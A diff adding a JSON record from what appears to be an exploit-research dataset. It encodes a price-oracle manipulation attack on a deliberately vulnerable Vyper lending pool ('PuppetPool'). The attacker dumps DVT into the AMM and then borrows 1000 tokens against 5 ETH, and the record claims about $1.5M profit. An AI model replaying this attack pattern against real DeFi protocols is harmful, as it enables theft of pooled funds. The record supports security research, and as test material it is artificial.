@@ -1,0 +1,87 @@
+{
+  "schema_version": 1,
+  "action_schema_version": 1,
+  "sample_id": "puppet/Vuln_PuppetPool.vy",
+  "dataset_version": "rq3-extended-v2",
+  "engine_version": "v2-extended",
+  "mode": "G",
+  "seed": 4,
+  "setup_id": "puppet/Vuln_PuppetPool.vy",
+  "actions": [
+    {
+      "k": "swap",
+      "by": "attacker",
+      "token": "DVT",
+      "amount": {
+        "$tuple": [
+          "frac",
+          {
+            "$tuple": [
+              "bal",
+              "DVT",
+              "self"
+            ]
+          },
+          {
+            "$int": "1"
+          },
+          {
+            "$int": "4"
+          }
+        ]
+      }
+    },
+    {
+      "k": "call",
+      "by": "attacker",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "borrow(uint256,address)"
+        }
+      },
+      "args": [
+        {
+          "$tuple": [
+            "c",
+            {
+              "$int": "1000000000000000000000"
+            }
+          ]
+        },
+        {
+          "$tuple": [
+            "a",
+            "self"
+          ]
+        }
+      ],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "5000000000000000000"
+          }
+        ]
+      }
+    }
+  ],
+  "oracle_claim": {
+    "oracle": "O1",
+    "profit_usd": 1513294.2660040057,
+    "victim_loss_usd": 0.0,
+    "functions": [
+      "borrow"
+    ]
+  },
+  "expected_effect": {
+    "o1": true,
+    "o2": false,
+    "o3": false
+  },
+  "trace": [
+    "attacker: amm.swap(DVT, balance(DVT, self)*1/4)",
+    "attacker: target.borrow(1,000e18, self) value=5e18"
+  ],
+  "artifact_hash": "3247cf79edae22c15d16b7f9e13ca06caab27cef14bf1b56d58994ea20b24a37"
+}
